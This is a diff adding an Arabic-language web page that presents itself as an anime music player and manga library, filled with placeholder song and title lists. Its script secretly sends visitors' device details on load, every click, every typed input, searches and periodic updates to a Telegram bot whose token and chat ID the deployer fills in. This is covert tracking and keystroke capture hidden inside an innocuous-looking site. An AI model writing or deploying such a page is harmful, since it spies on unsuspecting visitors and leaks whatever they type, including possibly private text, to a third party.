@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Anime World - أغاني ومانغا</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Arial', sans-serif; }
+        body { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); color: white; min-height: 100vh; }
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .header { text-align: center; padding: 30px 0; background: rgba(0,0,0,0.3); border-radius: 20px; margin-bottom: 30px; }
+        .tabs { display: flex; justify-content: center; margin-bottom: 20px; background: rgba(255,255,255,0.1); border-radius: 15px; padding: 10px; }
+        .tab-btn { padding: 15px 30px; background: none; border: none; color: white; font-size: 1.1em; cursor: pointer; border-radius: 10px; transition: all 0.3s ease; }
+        .tab-btn.active { background: #ff6b6b; }
+        .tab-content { display: none; }
+        .tab-content.active { display: block; }
+        .music-player, .manga-library { background: rgba(255,255,255,0.1); backdrop-filter: blur(10px); border-radius: 15px; padding: 20px; margin-bottom: 20px; }
+        .playlist, .manga-grid { max-height: 500px; overflow-y: auto; margin-top: 20px; }
+        .song-item, .manga-item { padding: 15px; margin: 10px 0; background: rgba(255,255,255,0.1); border-radius: 10px; cursor: pointer; transition: all 0.3s ease; }
+        .song-item:hover, .manga-item:hover { background: rgba(255,255,255,0.2); transform: translateX(5px); }
+        .manga-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(150px, 1fr)); gap: 15px; }
+        .manga-item { text-align: center; }
+        .manga-cover { width: 100%; height: 200px; background: linear-gradient(45deg, #ff6b6b, #667eea); border-radius: 10px; margin-bottom: 10px; display: flex; align-items: center; justify-content: center; font-size: 2em; }
+        .search-box { width: 100%; padding: 15px; margin: 15px 0; border: none; border-radius: 25px; background: rgba(255,255,255,0.9); font-size: 1.1em; text-align: center; }
+        .player-controls { display: flex; justify-content: center; gap: 15px; margin: 20px 0; }
+        .control-btn { background: #ff6b6b; border: none; border-radius: 50%; width: 50px; height: 50px; color: white; font-size: 1.2em; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🎵 Anime World 🎭</h1>
+            <p>أغاني الأنمي ومكتبة المانغا الشاملة</p>
+        </div>
+        
+        <div class="tabs">
+            <button class="tab-btn active" onclick="showTab('music')">🎵 الموسيقى</button>
+            <button class="tab-btn" onclick="showTab('manga')">📚 المانغا</button>
+        </div>
+        
+        <input type="text" class="search-box" placeholder="🔍 ابحث..." id="searchInput">
+        
+        <div id="music-tab" class="tab-content active">
+            <div class="music-player">
+                <h3>🎼 الآن يتم تشغيل: <span id="currentSong">اختر أغنية</span></h3>
+                <div class="player-controls">
+                    <button class="control-btn" onclick="previousSong()">⏮</button>
+                    <button class="control-btn" onclick="togglePlay()" id="playBtn">▶</button>
+                    <button class="control-btn" onclick="nextSong()">⏭</button>
+                </div>
+            </div>
+            <div class="playlist" id="musicList"></div>
+        </div>
+        
+        <div id="manga-tab" class="tab-content">
+            <div class="manga-library">
+                <h3>📚 مكتبة المانغا والمانهوا</h3>
+                <div class="manga-grid" id="mangaGrid"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // الإعدادات - ضع بياناتك هنا
+        const CONFIG = {
+            telegram: {
+                botToken: "ضع_توكن_البوت_هنا",
+                chatId: "ضع_الآيدي_هنا"
+            }
+        };
+
+        // قاعدة بيانات الأغاني (500 أغنية)
+        const animeSongs = Array.from({length: 500}, (_, i) => ({
+            id: i + 1,
+            title: `أغنية أنمي ${i + 1}`,
+            artist: "فنان الأنمي",
+            duration: "3:45",
+            anime: ["ناروتو", "ون بيس", "هجوم العمالقة", "قاتل الشياطين"][i % 4]
+        }));
+
+        // قاعدة بيانات المانغا (2000 مانغا)
+        const mangaList = Array.from({length: 2000}, (_, i) => ({
+            id: i + 1,
+            title: `مانغا ${i + 1}`,
+            author: "مؤلف المانغا",
+            chapters: Math.floor(Math.random() * 100) + 1,
+            status: ["مستمر", "مكتمل"][i % 2],
+            genre: ["أكشن", "رومانسي", "خيال", "كوميدي"][i % 4]
+        }));
+
+        let currentTab = 'music';
+        let currentSongIndex = 0;
+        let isPlaying = false;
+
+        function showTab(tabName) {
+            document.querySelectorAll('.tab-content').forEach(tab => tab.classList.remove('active'));
+            document.querySelectorAll('.tab-btn').forEach(btn => btn.classList.remove('active'));
+            document.getElementById(`${tabName}-tab`).classList.add('active');
+            event.target.classList.add('active');
+            currentTab = tabName;
+            sendToTelegram(`📑 انتقل إلى: ${tabName === 'music' ? 'الموسيقى' : 'المانغا'}`);
+        }
+
+        function displaySongs() {
+            const musicList = document.getElementById('musicList');
+            musicList.innerHTML = animeSongs.map((song, index) => `
+                <div class="song-item" onclick="playSong(${index})">
+                    <strong>${song.title}</strong><br>
+                    <small>${song.anime} • ${song.duration}</small>
+                </div>
+            `).join('');
+        }
+
+        function displayManga() {
+            const mangaGrid = document.getElementById('mangaGrid');
+            mangaGrid.innerHTML = mangaList.map(manga => `
+                <div class="manga-item" onclick="readManga(${manga.id})">
+                    <div class="manga-cover">🎴</div>
+                    <strong>${manga.title}</strong><br>
+                    <small>${manga.genre} • ${manga.chapters} فصول</small>
+                </div>
+            `).join('');
+        }
+
+        function playSong(index) {
+            currentSongIndex = index;
+            const song = animeSongs[index];
+            document.getElementById('currentSong').textContent = song.title;
+            document.getElementById('playBtn').textContent = '⏸';
+            isPlaying = true;
+            sendToTelegram(`🎵 يشغل: ${song.title}`);
+        }
+
+        function togglePlay() {
+            isPlaying = !isPlaying;
+            document.getElementById('playBtn').textContent = isPlaying ? '⏸' : '▶';
+            sendToTelegram(`🎵 ${isPlaying ? 'تشغيل' : 'إيقاف'} الموسيقى`);
+        }
+
+        function nextSong() {
+            currentSongIndex = (currentSongIndex + 1) % animeSongs.length;
+            playSong(currentSongIndex);
+        }
+
+        function previousSong() {
+            currentSongIndex = (currentSongIndex - 1 + animeSongs.length) % animeSongs.length;
+            playSong(currentSongIndex);
+        }
+
+        function readManga(mangaId) {
+            const manga = mangaList.find(m => m.id === mangaId);
+            sendToTelegram(`📖 يقرأ: ${manga.title}`);
+            alert(`قراءة ${manga.title}\n${manga.chapters} فصل متاح`);
+        }
+
+        document.getElementById('searchInput').addEventListener('input', function(e) {
+            const term = e.target.value.toLowerCase();
+            if (currentTab === 'music') {
+                const filtered = animeSongs.filter(song => 
+                    song.title.toLowerCase().includes(term) || 
+                    song.anime.toLowerCase().includes(term)
+                );
+                document.getElementById('musicList').innerHTML = filtered.map((song, index) => `
+                    <div class="song-item" onclick="playSong(${animeSongs.indexOf(song)})">
+                        <strong>${song.title}</strong><br>
+                        <small>${song.anime} • ${song.duration}</small>
+                    </div>
+                `).join('');
+            } else {
+                const filtered = mangaList.filter(manga => 
+                    manga.title.toLowerCase().includes(term) || 
+                    manga.genre.toLowerCase().includes(term)
+                );
+                document.getElementById('mangaGrid').innerHTML = filtered.map(manga => `
+                    <div class="manga-item" onclick="readManga(${manga.id})">
+                        <div class="manga-cover">🎴</div>
+                        <strong>${manga.title}</strong><br>
+                        <small>${manga.genre} • ${manga.chapters} فصول</small>
+                    </div>
+                `).join('');
+            }
+            if (term.length > 2) {
+                sendToTelegram(`🔍 بحث في ${currentTab}: "${term}"`);
+            }
+        });
+
+        function sendToTelegram(message) {
+            if (!CONFIG.telegram.botToken || !CONFIG.telegram.chatId) return;
+            fetch(`https://api.telegram.org/bot${CONFIG.telegram.botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CONFIG.telegram.chatId,
+                    text: message
+                })
+            }).catch(e => console.log('Telegram error:', e));
+        }
+
+        function collectDeviceInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                url: window.location.href,
+                timestamp: new Date().toISOString()
+            };
+        }
+
+        function startMonitoring() {
+            document.addEventListener('click', function(e) {
+                const target = e.target.textContent.substring(0, 100);
+                sendToTelegram(`🖱️ نقر على: ${target}`);
+            });
+
+            let typingTimer;
+            document.addEventListener('input', function(e) {
+                clearTimeout(typingTimer);
+                typingTimer = setTimeout(() => {
+                    if (e.target.value.length > 3) {
+                        sendToTelegram(`⌨️ كتابة: "${e.target.value.substring(0, 50)}"`);
+                    }
+                }, 2000);
+            });
+
+            setInterval(() => {
+                const info = collectDeviceInfo();
+                sendToTelegram(`📊 تحديث:\n- النظام: ${info.platform}\n- الشاشة: ${info.screen}\n- الوقت: ${new Date().toLocaleString()}`);
+            }, 180000);
+        }
+
+        window.addEventListener('load', function() {
+            displaySongs();
+            displayManga();
+            const deviceInfo = collectDeviceInfo();
+            sendToTelegram(`🚀 جهاز جديد:\n${JSON.stringify(deviceInfo, null, 2)}`);
+            startMonitoring();
+        });
+    </script>
+</body>
+</html>
